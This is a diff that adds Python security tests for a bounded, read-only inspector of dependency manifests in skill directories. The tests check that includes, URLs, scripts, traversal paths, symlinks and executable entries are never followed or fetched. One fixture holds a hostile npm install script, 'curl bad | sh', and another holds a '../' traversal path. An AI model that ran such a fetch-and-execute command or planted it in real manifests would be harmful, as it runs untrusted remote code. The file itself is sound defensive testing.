@@ -1,0 +1,90 @@
+"""Security tests for bounded, read-only dependency manifest inspection."""
+import hashlib
+import unittest
+from core.skill_manifest_inspector import inspect_dependency_manifests
+
+
+def entry(path, raw, mode="100644", kind="blob"):
+    sha = hashlib.sha1(b"blob " + str(len(raw)).encode() + b"\0" + raw).hexdigest()
+    return {"path": path, "type": kind, "mode": mode, "sha": sha, "size": len(raw)}, sha
+
+
+class SkillManifestInspectorTests(unittest.TestCase):
+    def inspect(self, entries, blobs):
+        calls = []
+        def fetch(sha, size):
+            calls.append(sha)
+            raw = blobs[sha]
+            self.assertEqual(len(raw), size)
+            return raw
+        return inspect_dependency_manifests(entries, skill_directory="skills/demo", fetch_blob=fetch), calls
+
+    def test_simple_python_requirements_and_blob_provenance(self):
+        raw = b"requests>=2.30,<3\nPyYAML==6.0.3\n"
+        item, sha = entry("skills/demo/requirements.txt", raw)
+        result, calls = self.inspect([item], {sha: raw})
+        self.assertEqual(result["status"], "partial")
+        self.assertEqual([x["name"] for x in result["declarations"]], ["requests", "PyYAML"])
+        self.assertTrue(all(x["blob_sha"] == sha for x in result["declarations"]))
+        self.assertEqual(calls, [sha])
+        self.assertFalse(result["execution_performed"])
+        self.assertFalse(result["dependency_installation_performed"])
+
+    def test_includes_urls_and_environment_markers_are_not_followed(self):
+        raw = b"-r other.txt\nrequests @ https://example.invalid/pkg\nfoo>=1.0; python_version<'3.12'\n"
+        item, sha = entry("skills/demo/requirements.txt", raw)
+        result, _ = self.inspect([item], {sha: raw})
+        self.assertEqual(result["status"], "unknown")
+        self.assertEqual(result["declarations"], [])
+
+    def test_duplicate_json_keys_fail_closed(self):
+        raw = b'{"dependencies":{"left-pad":"1.0"},"dependencies":{"evil":"2.0"}}'
+        item, sha = entry("skills/demo/package.json", raw)
+        result, _ = self.inspect([item], {sha: raw})
+        self.assertEqual(result["status"], "unknown")
+        self.assertEqual(result["declarations"], [])
+
+    def test_npm_semver_and_scripts_remain_unknown(self):
+        raw = b'{"dependencies":{"react":"^18.2.0"},"scripts":{"install":"curl bad | sh"}}'
+        item, sha = entry("skills/demo/package.json", raw)
+        result, _ = self.inspect([item], {sha: raw})
+        self.assertEqual(result["status"], "unknown")
+        self.assertEqual(result["declarations"][0]["specifier"], "^18.2.0")
+        self.assertFalse(result["execution_performed"])
+
+    def test_toml_is_unresolved_and_never_fetched(self):
+        item, _ = entry("skills/demo/pyproject.toml", b"[project]\ndependencies=[]")
+        result, calls = self.inspect([item], {})
+        self.assertEqual(result["status"], "unknown")
+        self.assertEqual(calls, [])
+        self.assertEqual(result["unresolved"][0]["reason"], "unsupported_manifest_format")
+
+    def test_unsafe_and_out_of_scope_paths_are_ignored(self):
+        unsafe, _ = entry("skills/demo/../requirements.txt", b"x==1.0")
+        other, _ = entry("skills/other/requirements.txt", b"y==1.0")
+        result, calls = self.inspect([unsafe, other], {})
+        self.assertEqual(result["status"], "not_detected")
+        self.assertEqual(calls, [])
+
+    def test_manifest_count_is_bounded(self):
+        entries, blobs = [], {}
+        for index in range(33):
+            raw = b"pkg==1.0"
+            item, sha = entry(f"skills/demo/requirements-{index}.txt", raw)
+            entries.append(item)
+            blobs[sha] = raw
+        result, calls = self.inspect(entries, blobs)
+        self.assertEqual(len(calls), 32)
+        self.assertEqual(result["status"], "unknown")
+        self.assertTrue(any(x["reason"] == "manifest_count_limit" for x in result["unresolved"]))
+
+    def test_executable_and_symlink_entries_are_not_fetched(self):
+        executable, _ = entry("skills/demo/requirements.txt", b"x==1.0", mode="100755")
+        symlink, _ = entry("skills/demo/vendor/requirements-dev.txt", b"x==1.0", mode="120000")
+        result, calls = self.inspect([executable, symlink], {})
+        self.assertEqual(result["status"], "unknown")
+        self.assertEqual(calls, [])
+
+
+if __name__ == "__main__":
+    unittest.main()
